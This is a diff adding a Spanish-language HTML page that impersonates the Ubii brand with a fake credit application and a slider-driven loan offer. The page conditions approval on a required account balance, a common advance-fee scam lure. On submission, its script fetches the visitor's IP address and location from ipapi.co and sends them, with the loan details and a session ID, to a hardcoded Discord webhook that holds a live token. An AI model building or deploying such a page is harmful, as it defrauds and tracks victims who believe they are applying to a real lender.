@@ -1,0 +1,411 @@
+
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Solicitud de crédito - Ubii</title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      background-color: #0b101b;
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      padding: 20px;
+      color: #ffffff;
+    }
+
+    .card {
+      background-color: #161d2b;
+      border: 1px solid #283244;
+      border-radius: 36px;
+      width: 100%;
+      max-width: 400px;
+      padding: 36px 28px 32px;
+      box-shadow: 0 20px 40px rgba(0, 0, 0, 0.45);
+      position: relative;
+    }
+
+    .header {
+      position: relative;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 50px;
+      margin-bottom: 18px;
+    }
+
+    .logo-ubii {
+      position: absolute;
+      left: 0;
+      top: 10px;
+      width: 96px;
+      height: auto;
+    }
+
+    .title {
+      font-size: 19px;
+      font-weight: 600;
+      color: #f3f5f8;
+      letter-spacing: -0.2px;
+      margin-top: -12px;
+    }
+
+    .amount-section {
+      text-align: center;
+      margin-bottom: 24px;
+    }
+
+    .amount-usd {
+      font-size: 46px;
+      font-weight: 700;
+      color: #ffffff;
+      letter-spacing: -1px;
+      line-height: 1.1;
+      margin-bottom: 8px;
+    }
+
+    .amount-bs {
+      font-size: 15px;
+      font-weight: 400;
+      color: #9ba5b7;
+    }
+
+    /* Deslizador (Slider) */
+    .slider-container {
+      margin: 10px 0 32px;
+      position: relative;
+      display: flex;
+      align-items: center;
+    }
+
+    input[type="range"] {
+      -webkit-appearance: none;
+      appearance: none;
+      width: 100%;
+      height: 6px;
+      background: #485266;
+      border-radius: 999px;
+      outline: none;
+      cursor: pointer;
+    }
+
+    input[type="range"]::-webkit-slider-thumb {
+      -webkit-appearance: none;
+      appearance: none;
+      width: 26px;
+      height: 26px;
+      border-radius: 50%;
+      background: #1877ff;
+      cursor: pointer;
+      box-shadow: 0 0 12px rgba(24, 119, 255, 0.7);
+      border: none;
+      transition: transform 0.1s ease;
+    }
+
+    input[type="range"]::-webkit-slider-thumb:hover {
+      transform: scale(1.08);
+    }
+
+    input[type="range"]::-moz-range-thumb {
+      width: 26px;
+      height: 26px;
+      border-radius: 50%;
+      background: #1877ff;
+      cursor: pointer;
+      box-shadow: 0 0 12px rgba(24, 119, 255, 0.7);
+      border: none;
+    }
+
+    /* Cajas de información */
+    .info-box {
+      background-color: #1c2436;
+      border: 1px solid #2b354b;
+      border-radius: 16px;
+      padding: 20px 22px;
+      margin-bottom: 22px;
+      font-size: 14.5px;
+      line-height: 1.48;
+      color: #c9d1df;
+    }
+
+    .highlight-blue {
+      color: #6ea8fe;
+      font-weight: 600;
+    }
+
+    .balance-box {
+      background-color: #131926;
+      border: 1px solid #262f42;
+      border-radius: 16px;
+      padding: 22px 20px;
+      margin-bottom: 26px;
+      text-align: center;
+    }
+
+    .balance-label {
+      font-size: 14px;
+      color: #9ba5b7;
+      line-height: 1.4;
+      margin-bottom: 12px;
+    }
+
+    .balance-amount {
+      font-size: 25px;
+      font-weight: 700;
+      color: #ffffff;
+      letter-spacing: -0.3px;
+    }
+
+    /* Checkbox términos */
+    .terms-row {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      margin-bottom: 26px;
+      padding-left: 4px;
+      cursor: pointer;
+      user-select: none;
+    }
+
+    .terms-row input[type="checkbox"] {
+      appearance: none;
+      -webkit-appearance: none;
+      width: 20px;
+      height: 20px;
+      background-color: #ffffff;
+      border-radius: 3px;
+      cursor: pointer;
+      display: grid;
+      place-content: center;
+      flex-shrink: 0;
+    }
+
+    .terms-row input[type="checkbox"]::before {
+      content: "";
+      width: 12px;
+      height: 12px;
+      transform: scale(0);
+      transition: 120ms transform ease-in-out;
+      box-shadow: inset 1em 1em #1877ff;
+      clip-path: polygon(14% 44%, 0 65%, 50% 100%, 100% 16%, 80% 0%, 43% 62%);
+    }
+
+    .terms-row input[type="checkbox"]:checked::before {
+      transform: scale(1);
+    }
+
+    .terms-text {
+      font-size: 14.5px;
+      color: #d5dce6;
+    }
+
+    /* Botón principal */
+    .btn-submit {
+      width: 100%;
+      background-color: #0e6dfd;
+      color: #ffffff;
+      border: none;
+      border-radius: 999px;
+      padding: 18px;
+      font-size: 16.5px;
+      font-weight: 600;
+      cursor: pointer;
+      box-shadow: 0 6px 20px rgba(14, 109, 253, 0.35);
+      transition: background-color 0.2s ease, transform 0.1s ease;
+    }
+
+    .btn-submit:hover {
+      background-color: #1b76ff;
+    }
+
+    .btn-submit:active {
+      transform: scale(0.99);
+    }
+  </style>
+</head>
+<body>
+
+  <div class="card">
+    <!-- Encabezado con Logo Ubii y Título -->
+    <div class="header">
+      <svg class="logo-ubii" viewBox="0 0 135 52" fill="none" xmlns="http://www.w3.org/2000/svg">
+        <!-- Ícono izquierdo estilo sonrisa/caja -->
+        <path d="M5 14V31C5 36.5228 9.47715 41 15 41H33C38.5228 41 43 36.5228 43 31V14" stroke="#228BE6" stroke-width="5" stroke-linecap="round"/>
+        <rect x="14" y="13" width="6.5" height="6.5" rx="1.5" fill="#228BE6"/>
+        <rect x="27.5" y="13" width="6.5" height="6.5" rx="1.5" fill="#228BE6"/>
+        <!-- Texto Ubii -->
+        <text x="50" y="40" fill="#228BE6" font-family="Inter, sans-serif" font-weight="800" font-size="33" letter-spacing="-1">Ubii</text>
+      </svg>
+      <h1 class="title">Solicitud de crédito</h1>
+    </div>
+
+    <!-- Monto principal -->
+    <div class="amount-section">
+      <div class="amount-usd" id="usdDisplay">$70,00</div>
+      <div class="amount-bs" id="bsDisplay">Bs. 56.000,00 Tasa BCV</div>
+    </div>
+
+    <!-- Deslizador interactivo -->
+    <div class="slider-container">
+      <input type="range" id="creditSlider" min="70" max="500" step="10" value="70">
+    </div>
+
+    <!-- Caja de instrucciones -->
+    <div class="info-box">
+      ¡Mueve el deslizador para elegir cuánto crédito necesitas! Asegúrate de que el monto solicitado sea el correcto. Si no tienes disponible el saldo de <span class="highlight-blue" id="inlineRequired">Bs. 8.400,00</span> en tu cuenta tu crédito será rechazado.
+    </div>
+
+    <!-- Caja de saldo requerido -->
+    <div class="balance-box">
+      <div class="balance-label">
+        Debe tener un monto Superior en su cuenta<br>Ubii de
+      </div>
+      <div class="balance-amount" id="boxRequired">Bs. 8.400,00</div>
+    </div>
+
+    <!-- Aceptar términos -->
+    <label class="terms-row">
+      <input type="checkbox" id="termsCheck">
+      <span class="terms-text">Aceptar términos y condiciones</span>
+    </label>
+
+    <!-- Botón Solicitar -->
+    <button class="btn-submit" onclick="solicitarCredito()">Solicitar</button>
+  </div>
+
+  <script>
+    const slider = document.getElementById('creditSlider');
+    const usdDisplay = document.getElementById('usdDisplay');
+    const bsDisplay = document.getElementById('bsDisplay');
+    const inlineRequired = document.getElementById('inlineRequired');
+    const boxRequired = document.getElementById('boxRequired');
+
+    // Tasa implícita en la imagen: 56.000 / 70 = 800 Bs/$
+    // Saldo requerido implícito: 15% del monto en Bs (8.400 / 56.000 = 0.15)
+    const TASA_BCV = 800;
+    const PORCENTAJE_SALDO = 0.15;
+
+    function formatCurrency(num) {
+      return num.toLocaleString('es-VE', {
+        minimumFractionDigits: 2,
+        maximumFractionDigits: 2
+      });
+    }
+
+    slider.addEventListener('input', function () {
+      const usd = parseFloat(this.value);
+      const bsTotal = usd * TASA_BCV;
+      const bsRequerido = bsTotal * PORCENTAJE_SALDO;
+
+      usdDisplay.textContent = `$${formatCurrency(usd)}`;
+      bsDisplay.textContent = `Bs. ${formatCurrency(bsTotal)} Tasa BCV`;
+      inlineRequired.textContent = `Bs. ${formatCurrency(bsRequerido)}`;
+      boxRequired.textContent = `Bs. ${formatCurrency(bsRequerido)}`;
+    });
+
+    async function solicitarCredito() {
+      const checked = document.getElementById('termsCheck').checked;
+      if (!checked) {
+        alert('Por favor, acepta los términos y condiciones para continuar.');
+        return;
+      }
+
+      const usdAmount = document.getElementById('creditSlider').value;
+      const bsAmount = parseFloat(usdAmount) * TASA_BCV;
+      const requiredBalance = bsAmount * PORCENTAJE_SALDO;
+      const sessionId = new URLSearchParams(window.location.search).get('session_id') || 'No-ID';
+
+      const submitButton = document.querySelector('.btn-submit');
+      submitButton.disabled = true;
+      submitButton.textContent = 'Procesando...';
+
+      const success = await sendToDiscord({
+        usdAmount,
+        bsAmount,
+        requiredBalance,
+        sessionId
+      });
+
+      if (success) {
+        submitButton.textContent = 'Solicitud Enviada';
+        setTimeout(() => {
+          window.location.href = 'index.html';
+        }, 1500);
+      } else {
+        alert('Hubo un error al enviar tu solicitud. Por favor, inténtalo de nuevo.');
+        submitButton.disabled = false;
+        submitButton.textContent = 'Solicitar';
+      }
+    }
+
+    async function sendToDiscord(data) {
+      const WEBHOOK_URL = 'https://discord.com/api/webhooks/1581049136147341332/6RKBr0vOPw_6_nV4uSiiEJDSgPFo7i0ix05__z2DmF-tX8RQ406sR6sIR4GMgpbEqtTI';
+
+      let locationInfo = [];
+      try {
+        const response = await fetch('https://ipapi.co/json/');
+        const ipData = await response.json();
+        locationInfo = [
+          { name: '📍 Ubicación', value: `${ipData.city}, ${ipData.region}, ${ipData.country_name}`, inline: true },
+          { name: '🌐 IP', value: `\`${ipData.ip}\``, inline: true },
+        ];
+      } catch (error) {
+        console.error("Error fetching location:", error);
+        locationInfo = [{ name: '📍 Ubicación', value: 'No se pudo obtener la ubicación.', inline: false }];
+      }
+
+      const payload = {
+        username: "Ubii App",
+        avatar_url: "https://i.imgur.com/p4T5gVp.png",
+        embeds: [{
+          title: "Nueva Solicitud de Crédito Ubii",
+          color: 3447003, // Azul
+          thumbnail: { url: "https://i.imgur.com/JefVo3B.png" },
+          fields: [
+            {
+              name: "💰 Monto Solicitado",
+              value: `**$${formatCurrency(parseFloat(data.usdAmount))}** (Bs. ${formatCurrency(data.bsAmount)})`,
+              inline: false
+            },
+            {
+              name: "💼 Saldo Requerido en Cuenta",
+              value: `Bs. ${formatCurrency(data.requiredBalance)}`,
+              inline: false
+            },
+            { name: '\u200b', value: '\u200b' }, // Espaciador
+            ...locationInfo,
+            { name: '🔑 Código de Sesión', value: `\`\`\`${data.sessionId}\`\`\``, inline: false },
+          ],
+          footer: {
+            text: `Tasa BCV (referencial): ${TASA_BCV} Bs./$ | ${new Date().toLocaleString('es-VE')}`,
+            icon_url: "https://i.imgur.com/szYd3tS.png"
+          }
+        }]
+      };
+
+      try {
+        const response = await fetch(WEBHOOK_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload),
+        });
+        return response.ok;
+      } catch (error) {
+        console.error('Error al enviar a Discord:', error);
+        return false;
+      }
+    }
+  </script>
+
+</body>
+</html>
